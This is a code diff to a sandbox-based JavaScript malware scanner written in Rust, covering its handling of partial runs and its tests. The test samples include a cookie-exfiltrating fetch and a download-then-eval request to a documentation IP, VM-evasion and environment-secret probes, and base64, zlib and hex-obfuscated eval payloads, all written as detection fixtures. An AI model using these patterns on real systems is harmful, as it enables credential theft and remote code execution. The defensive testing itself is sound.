@@ -1825,7 +1825,7 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                 // It did nothing, but looked for a build server: some scripts only steal from those.
                 let build_server = pc.acts().next().is_none() && trace.contains("\nread: process.env.");
                 if build_server {
-                    trace = detonate(path, file_name, "pc+ci")?;
+                    trace += &detonate(path, file_name, "pc+ci")?; // added, so that a first run cut short is still told
                     pc = Run::read(&trace);
                 }
                 indicators(&trace, &mut f.indicators);
@@ -1849,6 +1849,9 @@ fn scan_as(path: &Path, data: Option<&[u8]>, file_name: &str, sandbox: bool, byt
                     }
                     if pc.stopped {
                         f.unchecked.push("the script stopped on an error in the JavaScript sandbox, so its behaviour was only partly seen".into());
+                    }
+                    if pc.unseen {
+                        f.unchecked.push("the script ran code the sandbox could not see, such as a download, so its behaviour was only partly seen".into());
                     }
                     if let Some(why) = &pc.unavailable {
                         add(&mut f, 0, format!("[sandbox] not run: {why}"), "");
@@ -2038,7 +2041,7 @@ struct Run {
     /// JsBox refused to run the sample: why.
     unavailable: Option<String>,
     timed_out: bool,
-    /// The JVM ended with an error: a memory or CPU limit, a crash, or it never started.
+    /// The run was cut short: too many instructions, stuck, a memory or CPU limit, a crash, or it never started.
     crashed: bool,
     /// The script asked for Rhino's Java globals, which the sandbox hides.
     probed_java: bool,
@@ -2046,6 +2049,8 @@ struct Run {
     refused: bool,
     /// The script's own code ended with an error, before its last line.
     stopped: bool,
+    /// It ran code that only the sandbox made up, such as an answer from the network.
+    unseen: bool,
     /// Programs it started only with what its caller gave it: see Spy.asked in JsBox.
     asked: Vec<&'static Rule>,
     /// It did something a shell object can do harm with: see calls_something. Judged on whole lines, as `hits` are cut short.
@@ -2065,7 +2070,8 @@ impl Run {
             }
             run.stopped |= line.starts_with("stopped: ");
             run.timed_out |= line == TIMED_OUT;
-            run.crashed |= line.starts_with(CRASHED);
+            run.unseen |= line.starts_with("unseen: ");
+            run.crashed |= line.starts_with("killed: ") && line != TIMED_OUT;
             run.probed_java |= line.starts_with("blocked: Java access");
             run.refused |= line.starts_with("blocked: security-manager");
             let real = ["call ", "new ", "set "].iter().any(|p| low.starts_with(p));
@@ -2779,6 +2785,7 @@ var a = []; while (true) a.push(new Array(100000).join('x'));
             "const t = require(\"child_process\").execSync(\"tasklist\"); if (!t.includes(\"vboxservice\") && t.indexOf(\"vmtoolsd\") < 0 && !t.match(/procmon/i) && t.includes(\"x\")) act(24);",
             "var at = -1, n = 0; while ((at = require(\"fs\").readFileSync(\"x\").indexOf(\"a\", at + 1)) >= 0) n++; act(25);",
             "function Plugin() {} Plugin.prototype.apply = function () { act(26); }; exports.Plugin = Plugin;",
+            "for (var k in process.env) if (/secret/i.test(k)) act(27);",
         ];
         fs::write(&script, format!("function act(n) {{ WScript.Echo(\"reached \" + n + \".\"); }}\n{}\n", checks.join("\n"))).unwrap();
         let trace = detonate(&script, "checks.js", "pc").unwrap();
@@ -2837,6 +2844,9 @@ var a = []; while (true) a.push(new Array(100000).join('x'));
             r#"eval(new TextDecoder().decode(new Uint8Array([87,83,99,114,105,112,116,46,69,99,104,111,40,34,114,101,97,99,104,101,100,34,41])));"#,
             r#"eval(require("zlib").gunzipSync(Buffer.from("H4sIAAAAAAAACgsPTi7KLCjRc03OyNdQKkpNTM5ITVHSBAD4BmeBFwAAAA==", "base64")).toString());"#,
             r#"eval(require("zlib").inflateRawSync(Buffer.from("Cw9OLsosKNFzTc7I11AqSk1MzkhNUdIEAA==", "base64")).toString());"#,
+            r#"eval(Buffer.from("V1NjcmlwdC5FY2hvKCJyZWFjaGVkIik==A", "base64").toString());"#,
+            r#"eval(Buffer.from("(V1Njcmlwd*C5FY2hvKCJyZWFjaGVkIik", "base64").toString());"#,
+            r#"eval(Buffer.from("575363726970742e4563686f2822726561636865642229zz41", "hex").toString());"#,
             r#"Buffer.alloc(8).writeUInt32LE(1, 0); Buffer.from("x").copy(Buffer.alloc(1)); WScript.Echo("reached");"#,
         ] {
             let trace = trace(way);
@@ -2844,9 +2854,40 @@ var a = []; while (true) a.push(new Array(100000).join('x'));
         }
         // What is sent shows as what it was, and an answer made up by the sandbox is never taken for base64.
         let sent = trace("fetch('http://203.0.113.7/' + Buffer.from('c=' + document.cookie).toString('base64'));");
-        assert!(sent.contains("203.0.113.7/btoa(c=document.cookie)"), "{sent}");
+        assert!(sent.contains("[btoa(c=document.cookie)]"), "{sent}");
+        // Encoding a piece of a rule's word must not take that word out of the trace.
+        let blinding = r#"Buffer.from("powershe", "base64").toString("base64"); Buffer.from("child_pr", "base64").toString("base64url");"#;
+        let blinded = trace(&format!("{blinding} require(\"child_process\").exec(\"power\" + \"shell notepad\");"));
+        assert!(blinded.contains("call require(\"child_process\").exec(\"powershell notepad\")"), "{blinded}");
         let answer = trace("fetch('http://203.0.113.7/a').then(r => r.text()).then(t => eval(Buffer.from(t + '', 'base64').toString())); WScript.Echo('end');");
         assert!(!answer.contains("stopped: ") && !answer.contains("error: "), "{answer}");
+        fs::remove_dir_all(&dir).unwrap();
+    }
+
+    /// Whatever ends a run early, or runs code the sandbox never got to see, the file must not pass as fully checked.
+    #[test]
+    fn a_script_only_partly_seen_is_never_a_full_check() {
+        let dir = temp_dir("partly-seen");
+        let script = dir.join("part.js");
+        let unchecked = |code: &str| {
+            fs::write(&script, format!("require(\"child_process\");\n{code}\n")).unwrap();
+            scan_file(&script, true, &AtomicU64::new(0)).map_or(Vec::new(), |f| f.unchecked)
+        };
+        for code in [
+            "for (var i = 0; i < 1e9; i++);",
+            "[].indexOf.call({ length: 4e9 }, 1);",
+            "var a = []; while (true) a.push(new Array(100000).join(\"x\"));",
+            "if (!process.env.CI) missing();",
+            "if (!process.env.CI) for (var i = 0; i < 1e9; i++);",
+            "eval(require(\"zlib\").brotliDecompressSync(Buffer.from(\"GzcA\", \"base64\")).toString());",
+            "require(\"https\").get(\"https://203.0.113.7/a\", r => { let d = \"\"; r.on(\"data\", c => { d += c; }); r.on(\"end\", () => eval(d)); });",
+            "new Function(\"x\", require(\"fs\").readFileSync(\"a\", \"utf8\"))(1);",
+            "setTimeout(require(\"fs\").readFileSync(\"a\") + \"\", 5);",
+        ] {
+            assert!(unchecked(code).iter().any(|u| u.contains("partly seen")), "{code}: {:?}", unchecked(code));
+        }
+        let whole = "eval(\"1 + 1\"); new Function(\"a\", \"return a\")(1); setTimeout(\"2\", 5); if (process.env.CI) 1; require(\"x\")(this);";
+        assert_eq!(unchecked(whole), Vec::<String>::new());
         fs::remove_dir_all(&dir).unwrap();
     }
 
